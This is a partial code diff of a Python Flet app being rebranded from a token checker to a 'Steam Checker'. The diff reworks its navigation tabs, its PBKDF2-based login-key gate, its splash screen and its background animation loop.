-                ft.NavigationDrawerDestination(icon=ICONS.LOGOUT, label="Clear Active Session"),
-            ],
-        )
 
     nav_bar = ft.NavigationBar(
         selected_index=0,
         on_change=lambda e: switch_tab(e.control.selected_index),
         destinations=[
-            ft.NavigationBarDestination(icon=ICONS.PERSON_OUTLINE, selected_icon=ICONS.PERSON, label="Single"),
-            ft.NavigationBarDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Multi"),
-            ft.NavigationBarDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Bans"),
+            ft.NavigationBarDestination(icon=ICONS.SPORTS_ESPORTS, label="Check"),
+            ft.NavigationBarDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Bulk"),
             ft.NavigationBarDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved"),
             ft.NavigationBarDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
+            ft.NavigationBarDestination(icon=ICONS.INFO_OUTLINE, selected_icon=ICONS.INFO, label="Info"),
         ],
     )
 
@@ -3409,165 +4210,92 @@ def main(page: ft.Page):
         expand=True,
         top=True,
         bottom=False,
-        content=ft.Container(
-            expand=True,
-            padding=ft.padding.only(top=10),
-            content=ft.Column(
-                [
-                    top_bar_container,
-                    ft.Container(content=content_switcher, padding=14, expand=True),
-                ],
-                expand=True,
-                spacing=0,
-            ),
-        ),
+        content=ft.Column([top_bar, ft.Container(content=content_switcher, padding=14, expand=True)], expand=True, spacing=0),
     )
 
-    # ===================== REBUILT ANIMATED GLASS LOGIN KEY PAGE =====================
-    key_gate_input = ft.TextField(
-        label="Enter Login Key (4–8 Characters)",
-        password=True,
-        can_reveal_password=True,
-        border_radius=14,
-        filled=True,
-        text_align=ft.TextAlign.CENTER,
-        width=260,
-    )
+    # ---------- Animated Login Key Gate ----------
+    key_gate_input = ft.TextField(label="Enter Login Key (4–8 Chars)", password=True, can_reveal_password=True, border_radius=14, filled=True, text_align=ft.TextAlign.CENTER, width=250)
     key_gate_err = ft.Text("", size=12, color="#EF4444", weight=ft.FontWeight.W_600)
-    key_gate_spinner = ft.ProgressRing(width=18, height=18, stroke_width=2.5, color="#FFFFFF", visible=False)
-    key_gate_ok_icon = ft.Icon(ICONS.CHECK_CIRCLE, color="#10B981", size=34, visible=False)
-    key_gate_btn_lbl = ft.Text("Verify & Unlock", color="#FFFFFF", weight=ft.FontWeight.BOLD, size=14)
+    key_gate_ok = ft.Icon(ICONS.CHECK_CIRCLE, color="#10B981", size=34, visible=False)
 
-    orb_top = ft.Container(
-        width=180,
-        height=180,
-        border_radius=999,
-        bgcolor="#334F46E5",
-        left=-40,
-        top=60,
-        animate_offset=ft.Animation(2400, "easeInOut"),
-        offset=ft.Offset(0, 0),
-    )
-    orb_bottom = ft.Container(
-        width=210,
-        height=210,
-        border_radius=999,
-        bgcolor="#2E06B6D4",
-        right=-50,
-        bottom=80,
-        animate_offset=ft.Animation(2600, "easeInOut"),
-        offset=ft.Offset(0, 0),
-    )
-
-    def do_unlock_login_key(e=None):
+    def do_unlock(e=None):
         ok, res = validate_login_key(key_gate_input.value)
         if not ok:
             key_gate_err.value = res
             page.update()
             return
+        if hmac.compare_digest(hash_pin_pbkdf2(res, pin_salt_stored), pin_hash_stored):
+            sec_state["unlocked"] = True
+            sec_state["vault_key"] = derive_vault_key(device_salt, res)
+            load_encrypted_data()
+            key_gate_err.value = ""
+            key_gate_ok.visible = True
+            page.update()
 
-        key_gate_err.value = ""
-        key_gate_spinner.visible = True
-        key_gate_btn_lbl.value = "Verifying..."
-        page.update()
-
-        def _verify():
-            check_hash = hash_pin_pbkdf2(res, pin_salt_stored)
-            if hmac.compare_digest(check_hash, pin_hash_stored):
-                sec_state["unlocked"] = True
-                sec_state["active_pin"] = res
-                sec_state["vault_key"] = derive_vault_key(device_salt, res)
-                load_encrypted_data()
-                key_gate_spinner.visible = False
-                key_gate_ok_icon.visible = True
-                key_gate_btn_lbl.value = "Unlocked!"
-                page.update()
-                time.sleep(0.45)
-                login_key_overlay.opacity = 0.0
+            def _fade():
+                time.sleep(0.4)
+                login_overlay.opacity = 0.0
                 page.update()
                 time.sleep(0.32)
-                login_key_overlay.visible = False
+                login_overlay.visible = False
                 key_gate_input.value = ""
-                key_gate_ok_icon.visible = False
-                key_gate_btn_lbl.value = "Verify & Unlock"
+                key_gate_ok.visible = False
                 render_shell_header()
                 render_active_screen()
-            else:
-                key_gate_spinner.visible = False
-                key_gate_btn_lbl.value = "Verify & Unlock"
-                key_gate_err.value = "Invalid login key. Please try again."
-                page.update()
 
-        threading.Thread(target=_verify, daemon=True).start()
+            threading.Thread(target=_fade, daemon=True).start()
+        else:
+            key_gate_err.value = "Invalid login key."
+            page.update()
 
-    key_gate_input.on_submit = do_unlock_login_key
-
-    key_gate_btn = ft.Container(
-        width=260,
-        gradient=ft.LinearGradient(colors=["#4F46E5", "#06B6D4"]),
-        border_radius=14,
-        padding=13,
-        ink=True,
-        scale=1.0,
-        animate_scale=ft.Animation(120, "easeOut"),
-        content=ft.Row([key_gate_spinner, key_gate_btn_lbl], alignment=ft.MainAxisAlignment.CENTER, spacing=8),
-    )
-    key_gate_btn.on_click = bounce_click(key_gate_btn, do_unlock_login_key)
-
-    login_key_card = ft.Container(
+    key_gate_input.on_submit = do_unlock
+    login_card = ft.Container(
         border_radius=24,
         padding=24,
-        width=320,
-        animate=ft.Animation(300, "easeOut"),
+        width=315,
+        animate=ft.Animation(280, "easeOut"),
         content=ft.Column(
             [
                 ft.Container(
                     width=64,
                     height=64,
                     border_radius=20,
-                    gradient=ft.LinearGradient(colors=["#4F46E5", "#06B6D4"]),
+                    gradient=ft.LinearGradient(colors=["#0284C7", "#4F46E5"]),
                     alignment=ft.alignment.center,
-                    shadow=ft.BoxShadow(blur_radius=20, color="#444F46E5", offset=ft.Offset(0, 6)),
+                    shadow=ft.BoxShadow(blur_radius=20, color="#440284C7", offset=ft.Offset(0, 6)),
                     content=ft.Icon(ICONS.LOCK_OUTLINE, color="#FFFFFF", size=30),
                 ),
-                ft.Text("Grim Vault Access", size=20, weight=ft.FontWeight.BOLD),
+                ft.Text("Steam Checker Access", size=19, weight=ft.FontWeight.BOLD),
                 ft.Text("Enter your 4–8 character login key", size=12, color="#94A3B8"),
                 key_gate_input,
                 key_gate_err,
-                key_gate_ok_icon,
-                key_gate_btn,
+                key_gate_ok,
+                gradient_btn("Verify & Unlock", ICONS.LOCK_OPEN, ["#0284C7", "#4F46E5"], do_unlock),
             ],
             horizontal_alignment=ft.CrossAxisAlignment.CENTER,
             spacing=10,
         ),
     )
-
-    login_key_overlay = ft.Container(
+    login_overlay = ft.Container(
         expand=True,
         visible=sec_state["pin_enabled"],
         opacity=1.0,
         animate_opacity=ft.Animation(320, "easeOut"),
-        content=ft.Stack(
-            [
-                orb_top,
-                orb_bottom,
-                ft.Container(expand=True, alignment=ft.alignment.center, content=login_key_card),
-            ],
-            expand=True,
-        ),
+        alignment=ft.alignment.center,
+        content=login_card,
     )
 
-    # ===================== ANIMATED SPLASH OVERLAY =====================
+    # ---------- Animated Splash Overlay ----------
     splash_logo = ft.Container(
-        width=82,
-        height=82,
-        border_radius=24,
-        gradient=ft.LinearGradient(colors=["#4F46E5", "#06B6D4"]),
+        width=86,
+        height=86,
+        border_radius=26,
+        gradient=ft.LinearGradient(begin=ft.alignment.top_left, end=ft.alignment.bottom_right, colors=["#0284C7", "#2563EB", "#4F46E5"]),
         alignment=ft.alignment.center,
-        shadow=ft.BoxShadow(blur_radius=26, color="#554F46E5", offset=ft.Offset(0, 10)),
-        scale=0.65,
-        animate_scale=ft.Animation(480, "bounceOut"),
-        content=ft.Text("G", size=36, weight=ft.FontWeight.W_900, color="#FFFFFF"),
+        shadow=ft.BoxShadow(blur_radius=28, color="#660284C7", offset=ft.Offset(0, 10)),
+        scale=0.55,
+        animate_scale=ft.Animation(520, "bounceOut"),
+        content=ft.Icon(ICONS.SPORTS_ESPORTS, color="#FFFFFF", size=42),
     )
     splash_overlay = ft.Container(
         expand=True,
@@ -3577,12 +4305,12 @@ def main(page: ft.Page):
         content=ft.Column(
             [
                 splash_logo,
-                ft.Text("GRIM TOKEN CHECKER", size=21, weight=ft.FontWeight.W_900, color="#4F46E5"),
-                ft.Text(f"v{APP_VERSION} • by {OWNER_NAME}", size=12, color="#64748B"),
+                ft.Text("STEAM CHECKER", size=22, weight=ft.FontWeight.W_900, color="#38BDF8"),
+                ft.Text(f"v{APP_VERSION} • Glass Motion • by {OWNER_NAME}", size=11, color="#94A3B8"),
                 ft.Container(
-                    width=150,
+                    width=160,
                     margin=ft.margin.only(top=8),
-                    content=ft.ProgressBar(color="#4F46E5", bgcolor="#334F46E5", border_radius=8),
+                    content=ft.ProgressBar(color="#38BDF8", bgcolor="#2638BDF8", border_radius=8),
                 ),
             ],
             horizontal_alignment=ft.CrossAxisAlignment.CENTER,
@@ -3595,65 +4323,63 @@ def main(page: ft.Page):
         th = T()
         page.theme_mode = th["mode"]
         page.bgcolor = th["page_bg"]
-        bg_shell.gradient = ft.LinearGradient(
-            begin=ft.alignment.top_left,
-            end=ft.alignment.bottom_right,
-            colors=th["bg_grad"],
-        )
+        bg_shell.gradient = ft.LinearGradient(begin=ft.alignment.top_left, end=ft.alignment.bottom_right, colors=th["bg_grad"])
+        orb_bg_1.bgcolor = th["orb_1"]
+        orb_bg_2.bgcolor = th["orb_2"]
+        orb_bg_3.bgcolor = th["orb_3"]
         nav_bar.bgcolor = th["nav_bg"]
         nav_bar.indicator_color = th["nav_indicator"]
-        page.drawer = build_drawer()
-
-        # Login key page glass colors
-        login_key_overlay.gradient = ft.LinearGradient(
-            begin=ft.alignment.top_left,
-            end=ft.alignment.bottom_right,
-            colors=th["bg_grad"],
-        )
-        login_key_card.bgcolor = th["glass_bg"]
-        login_key_card.border = ft.border.all(1.2, th["glass_border"])
-        login_key_card.shadow = ft.BoxShadow(blur_radius=24, color=th["shadow"], offset=ft.Offset(0, 10))
-        key_gate_input.fill_color = th["input_bg"]
-        key_gate_input.border_color = th["card_border"]
-        key_gate_input.focused_border_color = th["accent"]
-        key_gate_input.color = th["text_primary"]
-
+        login_overlay.gradient = ft.LinearGradient(begin=ft.alignment.top_left, end=ft.alignment.bottom_right, colors=th["bg_grad"])
+        login_card.bgcolor = th["glass_bg"]
+        login_card.border = ft.border.all(1.2, th["glass_border"])
+        login_card.shadow = ft.BoxShadow(blur_radius=24, color=th["shadow"], offset=ft.Offset(0, 10))
         splash_overlay.bgcolor = th["page_bg"]
-
         render_shell_header()
         render_active_screen()
 
-    bg_shell.content = main_layout
-    root_stack = ft.Stack([bg_shell, login_key_overlay, splash_overlay], expand=True)
+    bg_shell.content = ft.Stack([orb_bg_1, orb_bg_2, orb_bg_3, main_layout], expand=True)
     page.navigation_bar = nav_bar
-    page.add(root_stack)
-
+    page.add(ft.Stack([bg_shell, login_overlay, splash_overlay], expand=True))
     apply_theme_global()
 
-    def _startup_anim():
+    # ---------- Background Motion Engine (Splash + Ambient Orbs + Status Pulse) ----------
+    def _motion_loop():
         time.sleep(0.08)
         splash_logo.scale = 1.0
-        page.update()
+        try:
+            page.update()
+        except Exception:
+            return
         time.sleep(0.95)
         splash_overlay.opacity = 0.0
-        page.update()
-        time.sleep(0.38)
+        try:
+            page.update()
+        except Exception:
+            return
+        time.sleep(0.4)
         splash_overlay.visible = False
-        page.update()
+        try:
+            page.update()
+        except Exception:
+            return
 
-        # Gentle ambient orb drift while login key gate is visible
-        step = False
-        while login_key_overlay.visible:
-            step = not step
-            orb_top.offset = ft.Offset(0.15 if step else 0.0, 0.12 if step else 0.0)
-            orb_bottom.offset = ft.Offset(-0.14 if step else 0.0, -0.10 if step else 0.0)
+        tick = 0
+        while True:
+            tick += 1
+            even = (tick % 2 == 0)
+            pulse_dot.scale = 1.35 if even else 0.85
+            if tick % 3 == 0:
+                flip = ((tick // 3) % 2 == 0)
+                orb_bg_1.offset = ft.Offset(0.14 if flip else 0.0, 0.10 if flip else 0.0)
+                orb_bg_2.offset = ft.Offset(-0.12 if flip else 0.0, -0.10 if flip else 0.0)
+                orb_bg_3.offset = ft.Offset(0.08 if not flip else -0.06, -0.08 if flip else 0.06)
             try:
                 page.update()
             except Exception:
                 break
-            time.sleep(2.4)
+            time.sleep(1.0)
 
-    threading.Thread(target=_startup_anim, daemon=True).start()
+    threading.Thread(target=_motion_loop, daemon=True).start()
 
 
 if __name__ == "__main__":
